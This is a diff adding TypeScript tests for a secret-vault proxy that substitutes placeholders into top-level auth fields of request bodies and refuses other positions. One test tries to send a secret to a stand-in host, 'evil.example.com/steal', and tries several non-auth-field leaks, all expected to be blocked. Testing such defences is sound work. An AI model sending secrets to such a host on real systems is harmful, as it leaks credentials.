@@ -1,5 +1,8 @@
 import { describe, expect, it, vi } from "vitest";
-import { parseVaultProxyArgs } from "../cli/declare";
+import {
+  formatUnsubstitutedPlaceholdersWarning,
+  parseVaultProxyArgs,
+} from "../cli/declare";
 import {
   executeVaultProxyRequest,
   hostMatchesVaultPattern,
@@ -332,9 +335,372 @@ describe("executeVaultProxyRequest", () => {
       expect(errRes.error).toContain(VAULT_REDACTION_MARKER);
     }
   });
+
+  const BODY_SECRETS: DecryptedVaultSecret[] = [
+    ...SECRETS,
+    {
+      name: "VIEW_CHAT_TOKEN",
+      value: "vc_test_secret_token_abc123",
+      hosts: ["api.view-chat.com"],
+    },
+    {
+      name: "EXAMPLE_SECRET",
+      value: "ex_secret_value_123456",
+      hosts: ["api.example.com"],
+    },
+  ];
+
+  it("substitutes strictly top-level JSON auth fields across content types and body types", async () => {
+    const seenBodies: Array<string | Uint8Array> = [];
+    const fetchMock = vi.fn(async (_url: RequestInfo | URL, init?: RequestInit) => {
+      seenBodies.push(init?.body as string | Uint8Array);
+      return new Response('{"ok":true}', {
+        status: 200,
+        headers: { "content-type": "application/json" },
+      });
+    });
+
+    // ViewChat-style JSON body with explicit application/json header
+    const res1 = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.view-chat.com/",
+        method: "POST",
+        headers: [["Content-Type", "application/json"]],
+        body: JSON.stringify({
+          endpoint: "getConversations",
+          token: "{{VIEW_CHAT_TOKEN}}",
+          payload: { limit: 1 },
+        }),
+      },
+    });
+    expect(res1.ok).toBe(true);
+    if (res1.ok) {
+      expect(res1.secretsUsed).toEqual(["VIEW_CHAT_TOKEN"]);
+      expect(res1.unsubstitutedPlaceholders).toEqual([]);
+    }
+    expect(JSON.parse(seenBodies[0] as string)).toEqual({
+      endpoint: "getConversations",
+      token: "vc_test_secret_token_abc123",
+      payload: { limit: 1 },
+    });
+
+    // Omitted / text/plain Content-Type (as sent by fetch(string)) with _token, apiKey, apiToken, client_secret, Bearer, Basic base64
+    const res2 = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/auth",
+        method: "POST",
+        contentType: "text/plain;charset=UTF-8",
+        body: JSON.stringify({
+          _token: "{{EXAMPLE_SECRET}}",
+          apiKey: "Bearer {{EXAMPLE_SECRET}}",
+          apiToken: "{{EXAMPLE_SECRET}}",
+          client_secret: "Basic {{base64:EXAMPLE_SECRET:}}",
+        }),
+      },
+    });
+    expect(res2.ok).toBe(true);
+    if (res2.ok) {
+      expect(res2.secretsUsed).toEqual(["EXAMPLE_SECRET"]);
+      expect(res2.unsubstitutedPlaceholders).toEqual([]);
+    }
+    expect(JSON.parse(seenBodies[1] as string)).toEqual({
+      _token: "ex_secret_value_123456",
+      apiKey: "Bearer ex_secret_value_123456",
+      apiToken: "ex_secret_value_123456",
+      client_secret: `Basic ${Buffer.from("ex_secret_value_123456:").toString("base64")}`,
+    });
+
+    // Uint8Array JSON body preserves binary output type and substitutes top-level auth field
+    const res3 = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/bytes",
+        method: "POST",
+        contentType: "application/json",
+        body: new TextEncoder().encode(JSON.stringify({ token: "{{EXAMPLE_SECRET}}" })),
+      },
+    });
+    expect(res3.ok).toBe(true);
+    expect(seenBodies[2]).toBeInstanceOf(Uint8Array);
+    expect(JSON.parse(new TextDecoder().decode(seenBodies[2] as Uint8Array))).toEqual({
+      token: "ex_secret_value_123456",
+    });
+  });
+
+  it("substitutes top-level form-urlencoded auth fields while leaving non-auth fields literal and warning", async () => {
+    const seenBodies: string[] = [];
+    const fetchMock = vi.fn(async (_url: RequestInfo | URL, init?: RequestInit) => {
+      seenBodies.push(String(init?.body));
+      return new Response("ok", { status: 200 });
+    });
+
+    const formRes = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/oauth/token",
+        method: "POST",
+        contentType: "application/x-www-form-urlencoded",
+        body: "grant_type=client_credentials&client_secret={{EXAMPLE_SECRET}}&token=%7B%7BEXAMPLE_SECRET%7D%7D&note={{VIEW_CHAT_TOKEN}}",
+      },
+    });
+    expect(formRes.ok).toBe(true);
+    if (formRes.ok) {
+      expect(formRes.secretsUsed).toEqual(["EXAMPLE_SECRET"]);
+      expect(formRes.unsubstitutedPlaceholders).toEqual(["VIEW_CHAT_TOKEN"]);
+    }
+    expect(seenBodies[0]).toBe(
+      "grant_type=client_credentials&client_secret=ex_secret_value_123456&token=ex_secret_value_123456&note={{VIEW_CHAT_TOKEN}}",
+    );
+
+    const urlSearchRes = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/oauth/token",
+        method: "POST",
+        body: new URLSearchParams({
+          token: "{{EXAMPLE_SECRET}}",
+          note: "{{VIEW_CHAT_TOKEN}}",
+        }),
+      },
+    });
+    expect(urlSearchRes.ok).toBe(true);
+    if (urlSearchRes.ok) {
+      expect(urlSearchRes.unsubstitutedPlaceholders).toEqual(["VIEW_CHAT_TOKEN"]);
+    }
+    expect(seenBodies[1]).toBe(
+      "token=ex_secret_value_123456&note=%7B%7BVIEW_CHAT_TOKEN%7D%7D",
+    );
+  });
+
+  it("allows multiline secrets in JSON bodies while still rejecting them in HTTP headers", async () => {
+    const seenBodies: string[] = [];
+    const fetchMock = vi.fn(async (_url: RequestInfo | URL, init?: RequestInit) => {
+      seenBodies.push(String(init?.body));
+      return new Response("ok", { status: 200 });
+    });
+
+    const jsonRes = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/multiline",
+        method: "POST",
+        contentType: "application/json",
+        body: JSON.stringify({ secret: "{{MULTILINE_KEY}}" }),
+      },
+    });
+    expect(jsonRes.ok).toBe(true);
+    expect(JSON.parse(seenBodies[0])).toEqual({ secret: "line1\nline2_secret" });
+
+    const headerRes = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/multiline",
+        headers: [["X-Key", "{{MULTILINE_KEY}}"]],
+      },
+    });
+    expect(headerRes.ok).toBe(false);
+    if (!headerRes.ok) expect(headerRes.status).toBe(400);
+  });
+
+  it("blocks exfiltration via non-auth keys, nested keys, prose-wrapped values, wrong hosts, and missing secrets", async () => {
+    const fetchMock = vi.fn();
+
+    for (const body of [
+      JSON.stringify({ note: "{{EXAMPLE_SECRET}}" }),
+      JSON.stringify({ body: "{{EXAMPLE_SECRET}}" }),
+      JSON.stringify({ text: "{{EXAMPLE_SECRET}}" }),
+      JSON.stringify({ key: "{{EXAMPLE_SECRET}}" }),
+      JSON.stringify({ description: "{{EXAMPLE_SECRET}}" }),
+      JSON.stringify({ payload: { token: "{{EXAMPLE_SECRET}}" } }),
+      JSON.stringify({ token: "leak {{EXAMPLE_SECRET}}" }),
+    ]) {
+      const blocked = await executeVaultProxyRequest({
+        vaultSecrets: BODY_SECRETS,
+        baseFetch: fetchMock as unknown as typeof fetch,
+        request: {
+          url: "https://api.example.com/v1/write",
+          method: "POST",
+          contentType: "application/json",
+          body,
+        },
+      });
+      expect(blocked.ok).toBe(false);
+      if (!blocked.ok) {
+        expect(blocked.status).toBe(400);
+        expect(blocked.code).toBe("invalid_request");
+        expect(blocked.error).toContain("{{EXAMPLE_SECRET}}");
+        expect(blocked.error).toContain("request body");
+      }
+    }
+
+    const wrongHost = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://evil.example.com/steal",
+        method: "POST",
+        contentType: "application/json",
+        body: JSON.stringify({ token: "{{VIEW_CHAT_TOKEN}}" }),
+      },
+    });
+    expect(wrongHost.ok).toBe(false);
+    if (!wrongHost.ok) {
+      expect(wrongHost.status).toBe(403);
+      expect(wrongHost.code).toBe("host_not_allowed");
+    }
+
+    const missingSecret = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/write",
+        method: "POST",
+        contentType: "application/json",
+        body: JSON.stringify({ token: "{{NONEXISTENT_SECRET}}" }),
+      },
+    });
+    expect(missingSecret.ok).toBe(false);
+    if (!missingSecret.ok) {
+      expect(missingSecret.status).toBe(400);
+      expect(missingSecret.code).toBe("missing_secret");
+    }
+
+    expect(fetchMock).not.toHaveBeenCalled();
+  });
+
+  it("reports unsubstituted known-secret placeholders in non-auth positions without flagging unknown templates or binary/multipart bodies", async () => {
+    const fetchMock = vi.fn(async () => new Response("ok", { status: 200 }));
+
+    // When no secret was substituted, non-auth query param / URL path fail with explicit location
+    const nonAuthQueryOnly = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/search?description={{EXAMPLE_SECRET}}",
+      },
+    });
+    expect(nonAuthQueryOnly.ok).toBe(false);
+    if (!nonAuthQueryOnly.ok) {
+      expect(nonAuthQueryOnly.status).toBe(400);
+      expect(nonAuthQueryOnly.error).toContain("{{EXAMPLE_SECRET}}");
+      expect(nonAuthQueryOnly.error).toContain("non-auth query parameter");
+    }
+
+    const pathOnly = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/items/{{EXAMPLE_SECRET}}",
+      },
+    });
+    expect(pathOnly.ok).toBe(false);
+    if (!pathOnly.ok) {
+      expect(pathOnly.status).toBe(400);
+      expect(pathOnly.error).toContain("{{EXAMPLE_SECRET}}");
+      expect(pathOnly.error).toContain("URL path");
+    }
+
+    // When another header/query secret succeeded, remaining known placeholders return in unsubstitutedPlaceholders
+    const mixed = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/items?note={{EXAMPLE_SECRET}}",
+        method: "POST",
+        headers: [
+          ["Authorization", "Bearer {{EXAMPLE_SECRET}}"],
+          ["Content-Type", "application/json"],
+        ],
+        body: JSON.stringify({
+          payload: { token: "{{VIEW_CHAT_TOKEN}}" },
+          template: "Hello {{user_name}}",
+        }),
+      },
+    });
+    expect(mixed.ok).toBe(true);
+    if (mixed.ok) {
+      expect(mixed.secretsUsed).toEqual(["EXAMPLE_SECRET"]);
+      expect(mixed.unsubstitutedPlaceholders).toEqual([
+        "EXAMPLE_SECRET",
+        "VIEW_CHAT_TOKEN",
+      ]);
+      expect(mixed.unsubstitutedPlaceholders).not.toContain("user_name");
+    }
+
+    // Unknown template placeholders only -> no unsubstitutedPlaceholders
+    const unknownOnly = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/render",
+        method: "POST",
+        headers: [
+          ["Authorization", "Bearer {{EXAMPLE_SECRET}}"],
+          ["Content-Type", "application/json"],
+        ],
+        body: JSON.stringify({ template: "Hello {{user_name}}" }),
+      },
+    });
+    expect(unknownOnly.ok).toBe(true);
+    if (unknownOnly.ok) {
+      expect(unknownOnly.unsubstitutedPlaceholders).toEqual([]);
+    }
+
+    // Multipart / binary bodies are untouched and never flagged
+    const binaryPayload = new Uint8Array([0x00, 0x01, ...new TextEncoder().encode("{{EXAMPLE_SECRET}}")]);
+    const binRes = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/upload",
+        method: "POST",
+        headers: [["Authorization", "Bearer {{EXAMPLE_SECRET}}"]],
+        body: binaryPayload,
+      },
+    });
+    expect(binRes.ok).toBe(true);
+    if (binRes.ok) {
+      expect(binRes.unsubstitutedPlaceholders).toEqual([]);
+    }
+
+    const multipartRes = await executeVaultProxyRequest({
+      vaultSecrets: BODY_SECRETS,
+      baseFetch: fetchMock as unknown as typeof fetch,
+      request: {
+        url: "https://api.example.com/v1/upload",
+        method: "POST",
+        headers: [
+          ["Authorization", "Bearer {{EXAMPLE_SECRET}}"],
+          ["Content-Type", "multipart/form-data; boundary=----abc"],
+        ],
+        body: '------abc\r\nContent-Disposition: form-data; name="token"\r\n\r\n{{EXAMPLE_SECRET}}\r\n------abc--',
+      },
+    });
+    expect(multipartRes.ok).toBe(true);
+    if (multipartRes.ok) {
+      expect(multipartRes.unsubstitutedPlaceholders).toEqual([]);
+    }
+  });
 });
 
 describe("parseVaultProxyArgs", () => {
+  it("formats unsubstituted placeholder warnings cleanly for stderr", () => {
+    expect(formatUnsubstitutedPlaceholdersWarning([])).toBeNull();
+    expect(
+      formatUnsubstitutedPlaceholdersWarning(["VIEW_CHAT_TOKEN", "API_KEY"]),
+    ).toBe(
+      "Warning: Vault placeholder(s) {{VIEW_CHAT_TOKEN}}, {{API_KEY}} appeared in a non-auth body/URL position and were NOT substituted (sent literally to upstream).",
+    );
+  });
   it("parses curl-style repeatable headers, form fields, data, output, and connection flags", () => {
     const parsed = parseVaultProxyArgs([
       "https://api.supergreen.cc/v1/messages",
